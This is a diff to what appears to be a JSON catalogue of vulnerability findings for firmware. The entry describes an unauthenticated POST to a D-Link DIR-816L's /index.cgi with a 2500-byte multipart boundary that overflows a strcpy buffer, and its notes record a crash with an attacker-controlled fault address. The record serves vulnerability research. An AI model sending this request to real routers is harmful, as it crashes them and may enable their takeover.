@@ -6,15 +6,25 @@
     {
       "id": "dlink-dir816l-253-indexcgi-contenttype-boundary",
       "cves": [],
-      "match": {"handler": "_read_multipart_form_data", "source_param": "CONTENT_TYPE", "sink": "strcpy"},
+      "match": {
+        "handler": "_read_multipart_form_data",
+        "source_param": "CONTENT_TYPE",
+        "sink": "strcpy"
+      },
       "transport": "http",
       "request": {
         "method": "POST",
         "target": "/index.cgi",
-        "headers": {"Content-Type": "multipart/form-data; boundary=<2500x A>"},
-        "body": ""
+        "headers": {
+          "Content-Type": "multipart/form-data; boundary=<2500x A>"
+        },
+        "body": "",
+        "executable": true,
+        "raw_http": true
       },
-      "evidence": {"type": "child_sigsegv"},
+      "evidence": {
+        "type": "child_sigsegv"
+      },
       "preconditions": [
         "boundary length >= ~2070 开始 200/0 空 body；2500 有 strace SIGSEGV（si_addr 低两位 0x4141），3 次重复。",
         "无认证；n=16 正常登录页是 control，n=2500 后再次 n=16 仍正常。",
